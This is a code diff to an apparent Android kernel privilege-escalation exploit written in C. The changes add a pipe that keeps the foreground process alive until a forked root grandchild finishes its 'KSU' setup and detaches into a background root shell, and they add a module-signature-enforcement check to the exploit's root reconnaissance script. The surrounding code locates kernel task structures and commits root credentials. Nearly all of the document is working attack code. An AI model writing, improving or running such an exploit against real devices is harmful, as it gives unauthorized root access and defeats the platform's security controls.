@@ -978,6 +978,8 @@ static void write_root_scripts(void) {
       "  echo '--- selinux ---'\n"
       "  cat /sys/fs/selinux/enforce 2>/dev/null\n"
       "  getenforce 2>/dev/null\n"
+      "  echo '--- module sig_enforce ---'\n"
+      "  cat /sys/module/module/parameters/sig_enforce 2>/dev/null\n"
       "  echo '--- modules ---'\n"
       "  cat /proc/modules 2>/dev/null | head -40\n"
       "  echo '--- ksu symbols ---'\n"
@@ -1109,13 +1111,13 @@ struct child_shared {
 };
 
 struct child_pipes {
-  int task_r, task_w, cmd_r, cmd_w, uid_r, uid_w;
+  int task_r, task_w, cmd_r, cmd_w, uid_r, uid_w, done_r, done_w;
   struct child_shared *sh;
 };
 
 static void child_main(struct child_pipes *p) {
   prctl(PR_SET_PDEATHSIG, SIGKILL);
-  close(p->task_r); close(p->cmd_w); close(p->uid_r);
+  close(p->task_r); close(p->cmd_w); close(p->uid_r); close(p->done_r);
   uintptr_t my_task = perf_find_task();
   write(p->task_w, &my_task, sizeof(my_task));
   close(p->task_w);
@@ -1168,7 +1170,8 @@ static void child_main(struct child_pipes *p) {
 
   pid_t gc = fork();
   if (gc == 0) {
-    setsid();
+    /* Do not setsid() yet: stay in the caller's session while live next-step
+     * output streams to the same terminal (rish/adb cuts off detached output). */
     /* The forked child gets cred == real_cred (copy_creds), so commit_creds
      * inside setresuid/setcon is legal here.  Doing this in the W2 child
      * itself trips BUG_ON(task->cred != task->real_cred). */
@@ -1219,6 +1222,9 @@ static void child_main(struct child_pipes *p) {
      * exploit's stdout before detaching into the background root shell. */
     run_root_capture("child_root");
     run_next_step_live();
+    /* Signal parent that live setup finished; then detach into background. */
+    close(p->done_w);
+    setsid();
     int nfd = open("/dev/null", O_RDWR);
     if (nfd >= 0) {
       dup2(nfd, 0); dup2(nfd, 1); dup2(nfd, 2);
@@ -1231,11 +1237,12 @@ static void child_main(struct child_pipes *p) {
 }
 
 static pid_t spawn_child(struct child_pipes *p) {
-  int p1[2], p2[2], p3[2];
-  if (pipe(p1) < 0 || pipe(p2) < 0 || pipe(p3) < 0) return -1;
+  int p1[2], p2[2], p3[2], p4[2];
+  if (pipe(p1) < 0 || pipe(p2) < 0 || pipe(p3) < 0 || pipe(p4) < 0) return -1;
   p->task_r = p1[0]; p->task_w = p1[1];
   p->cmd_r = p2[0]; p->cmd_w = p2[1];
   p->uid_r = p3[0]; p->uid_w = p3[1];
+  p->done_r = p4[0]; p->done_w = p4[1];
   p->sh = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
                MAP_SHARED | MAP_ANONYMOUS, -1, 0);
   if (p->sh == MAP_FAILED) { p->sh = NULL; return -1; }
@@ -1243,7 +1250,7 @@ static pid_t spawn_child(struct child_pipes *p) {
   pid_t child = fork();
   if (child < 0) { munmap(p->sh, 4096); p->sh = NULL; return -1; }
   if (child == 0) { child_main(p); _exit(1); }
-  close(p->task_w); close(p->cmd_r); close(p->uid_w);
+  close(p->task_w); close(p->cmd_r); close(p->uid_w); close(p->done_w);
   return child;
 }
 
@@ -1334,7 +1341,7 @@ int run_exploit(int argc, char **argv) {
 
   if (!child_task) {
     pr_info("perf returned 0, retrying...\n");
-    close(pipes.cmd_w); close(pipes.uid_r);
+    close(pipes.cmd_w); close(pipes.uid_r); close(pipes.done_r);
     if (pipes.sh) munmap(pipes.sh, 4096);
     waitpid(child, NULL, 0);
     child = spawn_child(&pipes);
@@ -1345,7 +1352,7 @@ int run_exploit(int argc, char **argv) {
 
   if (!child_task) {
     pr_error("Cannot find task_struct (perf blocked by seccomp?)\n");
-    close(pipes.cmd_w); close(pipes.uid_r);
+    close(pipes.cmd_w); close(pipes.uid_r); close(pipes.done_r);
     waitpid(child, NULL, 0);
     return 1;
   }
@@ -1399,11 +1406,21 @@ int run_exploit(int argc, char **argv) {
   close(pipes.cmd_w); close(pipes.uid_r);
 
   if (!got_root) {
+    close(pipes.done_r);
     pr_error("failed after 10 rounds\n");
     kill(child, SIGKILL);
     waitpid(child, NULL, 0);
     return 1;
   }
+
+  /* Keep this foreground process alive until the root grandchild has finished
+   * the live KSU setup. rish/adb close the session as soon as the foreground
+   * command exits, so returning early truncates live setup output. */
+  {
+    char c;
+    while (read(pipes.done_r, &c, 1) > 0) {}
+  }
+  close(pipes.done_r);
 
   TIMER("exploit complete");
   /* Leave the root shell service alive so the caller can attach a terminal
